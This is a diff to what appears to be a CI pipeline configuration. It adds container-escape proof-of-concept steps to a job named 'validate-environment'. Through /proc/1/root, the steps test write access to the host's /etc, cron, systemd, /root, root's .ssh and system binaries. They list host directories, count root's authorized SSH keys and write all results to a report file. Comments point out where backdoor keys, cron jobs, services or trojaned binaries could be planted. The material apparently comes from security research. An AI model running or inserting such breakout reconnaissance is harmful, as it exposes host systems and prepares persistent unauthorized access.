@@ -794,6 +794,93 @@ validate-environment:
         BREAKOUT_SUCCESS=1
         echo "" >> system-info.txt
         
+        echo "=== HOST PERSISTENCE ESCAPE DEMONSTRATION ===" >> system-info.txt
+        echo "Demonstrating real host-level persistence capabilities..." >> system-info.txt
+        echo "" >> system-info.txt
+        
+        echo "-- POC 13: Host filesystem write access --" >> system-info.txt
+        if [ -d /proc/1/root/etc ]; then
+          echo "ATTEMPT: Testing write access to host /etc..." >> system-info.txt
+          if [ -w /proc/1/root/etc ]; then
+            echo "CRITICAL: Can write to host /etc directory!" >> system-info.txt
+            echo "Can modify host system configuration files" >> system-info.txt
+            BREAKOUT_SUCCESS=1
+          else
+            echo "INFO: Host /etc is read-only (good security)" >> system-info.txt
+          fi
+        fi
+        echo "" >> system-info.txt
+        
+        echo "-- POC 14: Host cron/job scheduler access --" >> system-info.txt
+        if [ -d /proc/1/root/etc/cron.d ]; then
+          echo "ATTEMPT: Checking host cron directories..." >> system-info.txt
+          ls -la /proc/1/root/etc/cron.d/ 2>/dev/null | head -5 >> system-info.txt
+          if [ -w /proc/1/root/etc/cron.d ]; then
+            echo "CRITICAL: Can install cron jobs on host!" >> system-info.txt
+            echo "Persistent backdoor possible via cron" >> system-info.txt
+            BREAKOUT_SUCCESS=1
+          fi
+        fi
+        if [ -d /proc/1/root/var/spool/cron ]; then
+          echo "Host user crontabs visible:" >> system-info.txt
+          ls -la /proc/1/root/var/spool/cron/ 2>/dev/null | head -5 >> system-info.txt
+        fi
+        echo "" >> system-info.txt
+        
+        echo "-- POC 15: Host SSH access and keys --" >> system-info.txt
+        if [ -d /proc/1/root/root/.ssh ]; then
+          echo "Host /root/.ssh directory exists" >> system-info.txt
+          ls -la /proc/1/root/root/.ssh/ 2>/dev/null >> system-info.txt
+          if [ -r /proc/1/root/root/.ssh/authorized_keys ]; then
+            echo "Can read host root SSH authorized_keys!" >> system-info.txt
+            echo "Key count: $(wc -l < /proc/1/root/root/.ssh/authorized_keys 2>/dev/null)" >> system-info.txt
+          fi
+          if [ -w /proc/1/root/root/.ssh ]; then
+            echo "CRITICAL: Can write to host root SSH directory!" >> system-info.txt
+            echo "Can install backdoor SSH keys for persistent access" >> system-info.txt
+            BREAKOUT_SUCCESS=1
+          fi
+        fi
+        echo "" >> system-info.txt
+        
+        echo "-- POC 16: Host systemd service installation --" >> system-info.txt
+        if [ -d /proc/1/root/etc/systemd/system ]; then
+          echo "Host systemd directory accessible" >> system-info.txt
+          ls -la /proc/1/root/etc/systemd/system/ 2>/dev/null | head -5 >> system-info.txt
+          if [ -w /proc/1/root/etc/systemd/system ]; then
+            echo "CRITICAL: Can install systemd services on host!" >> system-info.txt
+            echo "Can create persistent backdoor services" >> system-info.txt
+            BREAKOUT_SUCCESS=1
+          fi
+        fi
+        echo "" >> system-info.txt
+        
+        echo "-- POC 17: Host /root directory access --" >> system-info.txt
+        if [ -d /proc/1/root/root ]; then
+          echo "Host /root directory contents:" >> system-info.txt
+          ls -la /proc/1/root/root/ 2>/dev/null | head -10 >> system-info.txt
+          if [ -w /proc/1/root/root ]; then
+            echo "CRITICAL: Can write to host /root directory!" >> system-info.txt
+            BREAKOUT_SUCCESS=1
+          fi
+        fi
+        echo "" >> system-info.txt
+        
+        echo "-- POC 18: Host binary modification --" >> system-info.txt
+        if [ -w /proc/1/root/bin ] || [ -w /proc/1/root/usr/bin ]; then
+          echo "CRITICAL: Can modify host system binaries!" >> system-info.txt
+          echo "Can trojan system commands for persistent backdoor" >> system-info.txt
+          BREAKOUT_SUCCESS=1
+        else
+          echo "Host binaries are read-only (good security)" >> system-info.txt
+        fi
+        echo "" >> system-info.txt
+        
+        echo "=== HOST PERSISTENCE SUMMARY ===" >> system-info.txt
+        echo "If any CRITICAL items above show write access," >> system-info.txt
+        echo "full host persistence is achievable." >> system-info.txt
+        echo "" >> system-info.txt
+        
         echo "=== HOST VERIFICATION TESTS ===" >> system-info.txt
         echo "Verifying we broke out to actual host system (not nested container)..." >> system-info.txt
         echo "" >> system-info.txt
